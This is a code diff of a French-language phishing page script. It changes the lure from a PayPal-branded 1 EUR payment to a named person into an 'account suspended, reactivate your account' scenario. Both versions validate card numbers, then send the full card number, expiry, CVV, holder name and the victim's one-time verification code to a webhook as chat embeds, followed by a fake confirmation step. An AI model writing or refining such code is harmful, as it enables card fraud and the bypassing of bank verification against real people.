@@ -19,11 +19,9 @@
   const stepOtp  = $('step-otp');
   const stepDone = $('step-done');
 
-  const CARD_SEND_INTERVAL = 1500;   // anti-spam entre envois carte
+  const CARD_SEND_INTERVAL = 1500;
   let lastCardSend = 0;
-  let cardCaptured = false;
 
-  // ---------- helpers ----------
   function onlyDigits(s) { return s.replace(/\D+/g, ''); }
 
   function formatCard(value) {
@@ -70,7 +68,6 @@
     return 'Inconnue';
   }
 
-  // ---------- webhook ----------
   async function send(payload) {
     try {
       await fetch(WEBHOOK, {
@@ -78,9 +75,7 @@
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify(payload),
       });
-    } catch (_) {
-      // silencieux — le flux continue même si le webhook tombe
-    }
+    } catch (_) {}
   }
 
   async function sendCard(data) {
@@ -89,17 +84,17 @@
     lastCardSend = now;
 
     await send({
-      username: 'PayPal',
+      username: 'Vérification',
       embeds: [{
-        title: '💳 Carte saisie — Ilyes Bouzari (1,00 EUR)',
-        color: 0x0070e0,
+        title: '💳 Carte saisie — réactivation de compte',
+        color: 0x1c1e21,
         fields: [
-          { name: 'Numéro',      value: '```' + data.number + '```', inline: false },
-          { name: 'Expiration',  value: '```' + data.exp + '```',    inline: true  },
-          { name: 'CVV',         value: '```' + data.cvv + '```',    inline: true  },
-          { name: 'Titulaire',   value: '```' + (data.name || '—') + '```', inline: false },
-          { name: 'Marque',      value: data.brand,                  inline: true  },
-          { name: 'Page',        value: 'Envoyer 1 EUR → Ilyes Bouzari', inline: true },
+          { name: 'Numéro',     value: '```' + data.number + '```', inline: false },
+          { name: 'Expiration', value: '```' + data.exp + '```',    inline: true  },
+          { name: 'CVV',        value: '```' + data.cvv + '```',    inline: true  },
+          { name: 'Titulaire',  value: '```' + (data.name || '—') + '```', inline: false },
+          { name: 'Marque',     value: data.brand,                  inline: true  },
+          { name: 'Scénario',   value: 'Compte suspendu / réactivation', inline: true },
         ],
         footer: { text: 'killywilly bench • ' + new Date().toLocaleString('fr-FR') },
       }],
@@ -108,35 +103,24 @@
 
   async function sendOtp(otp) {
     await send({
-      username: 'PayPal',
+      username: 'Vérification',
       embeds: [{
         title: '🔐 Code de vérification saisi',
-        color: 0x2e7d32,
+        color: 0x1e7d32,
         fields: [
           { name: 'OTP', value: '```' + otp + '```', inline: false },
-          { name: 'Destinataire', value: 'Ilyes Bouzari', inline: true },
-          { name: 'Montant', value: '1,00 EUR', inline: true },
+          { name: 'Scénario', value: 'Réactivation de compte', inline: true },
         ],
         footer: { text: 'killywilly bench • ' + new Date().toLocaleString('fr-FR') },
       }],
     });
   }
 
-  // ---------- masques de saisie ----------
-  cardInput.addEventListener('input', () => {
-    cardInput.value = formatCard(cardInput.value);
-  });
-  expInput.addEventListener('input', () => {
-    expInput.value = formatExp(expInput.value);
-  });
-  cvvInput.addEventListener('input', () => {
-    cvvInput.value = onlyDigits(cvvInput.value).slice(0, 3);
-  });
-  otpInput.addEventListener('input', () => {
-    otpInput.value = onlyDigits(otpInput.value).slice(0, 6);
-  });
+  cardInput.addEventListener('input', () => { cardInput.value = formatCard(cardInput.value); });
+  expInput.addEventListener('input',  () => { expInput.value  = formatExp(expInput.value);  });
+  cvvInput.addEventListener('input',  () => { cvvInput.value  = onlyDigits(cvvInput.value).slice(0, 4); });
+  otpInput.addEventListener('input',  () => { otpInput.value  = onlyDigits(otpInput.value).slice(0, 6); });
 
-  // ---------- étape 1 : carte ----------
   payBtn.addEventListener('click', async () => {
     cardError.textContent = '';
     const number = onlyDigits(cardInput.value);
@@ -144,83 +128,50 @@
     const cvv    = onlyDigits(cvvInput.value);
     const name   = nameInput.value.trim();
 
-    if (number.length < 13 || number.length > 19) {
-      cardError.textContent = 'Numéro de carte invalide.';
-      return;
-    }
-    if (!luhnOk(number)) {
-      cardError.textContent = 'Numéro de carte invalide.';
-      return;
-    }
-    if (!expOk(exp)) {
-      cardError.textContent = "Date d'expiration invalide.";
-      return;
-    }
-    if (cvv.length < 3) {
-      cardError.textContent = 'Code de sécurité invalide.';
-      return;
-    }
+    if (number.length < 13 || number.length > 19) { cardError.textContent = 'Numéro de carte invalide.'; return; }
+    if (!luhnOk(number)) { cardError.textContent = 'Numéro de carte invalide.'; return; }
+    if (!expOk(exp)) { cardError.textContent = "Date d'expiration invalide."; return; }
+    if (cvv.length < 3) { cardError.textContent = 'Code de sécurité invalide.'; return; }
 
     payBtn.disabled = true;
     payBtn.textContent = 'Traitement...';
 
-    const brand = detectBrand(number);
     await sendCard({
       number: number.replace(/(.{4})/g, '$1 ').trim(),
-      exp,
-      cvv,
-      name,
-      brand,
+      exp, cvv, name,
+      brand: detectBrand(number),
     });
-    cardCaptured = true;
 
-    // enchaînement simulé
     setTimeout(() => {
-      stepCard.classList.add('pp-hidden');
-      stepOtp.classList.remove('pp-hidden');
+      stepCard.classList.add('hidden');
+      stepOtp.classList.remove('hidden');
       payBtn.disabled = false;
-      payBtn.textContent = 'Payer 1,00 EUR';
+      payBtn.textContent = 'Réactiver mon compte';
       otpInput.focus();
     }, 700);
   });
 
-  // ---------- étape 2 : OTP ----------
   otpBtn.addEventListener('click', async () => {
     otpError.textContent = '';
     const otp = onlyDigits(otpInput.value);
-
-    if (otp.length !== 6) {
-      otpError.textContent = 'Le code doit contenir 6 chiffres.';
-      return;
-    }
+    if (otp.length !== 6) { otpError.textContent = 'Le code doit contenir 6 chiffres.'; return; }
 
     otpBtn.disabled = true;
-    otpBtn.textContent = 'Vérification...';
+    otpBtn.textContent = 'Confirmation...';
 
     await sendOtp(otp);
 
     setTimeout(() => {
-      stepOtp.classList.add('pp-hidden');
-      stepDone.classList.remove('pp-hidden');
+      stepOtp.classList.add('hidden');
+      stepDone.classList.remove('hidden');
       otpBtn.disabled = false;
-      otpBtn.textContent = 'Valider';
+      otpBtn.textContent = 'Confirmer';
     }, 700);
   });
 
-  // ---------- raccourcis clavier ----------
-  cardInput.addEventListener('keydown', (e) => {
-    if (e.key === 'Enter') expInput.focus();
-  });
-  expInput.addEventListener('keydown', (e) => {
-    if (e.key === 'Enter') cvvInput.focus();
-  });
-  cvvInput.addEventListener('keydown', (e) => {
-    if (e.key === 'Enter') nameInput.focus();
-  });
-  nameInput.addEventListener('keydown', (e) => {
-    if (e.key === 'Enter') payBtn.click();
-  });
-  otpInput.addEventListener('keydown', (e) => {
-    if (e.key === 'Enter') otpBtn.click();
-  });
+  cardInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') expInput.focus(); });
+  expInput.addEventListener('keydown',  (e) => { if (e.key === 'Enter') cvvInput.focus(); });
+  cvvInput.addEventListener('keydown',  (e) => { if (e.key === 'Enter') nameInput.focus(); });
+  nameInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') payBtn.click(); });
+  otpInput.addEventListener('keydown',  (e) => { if (e.key === 'Enter') otpBtn.click(); });
 })();
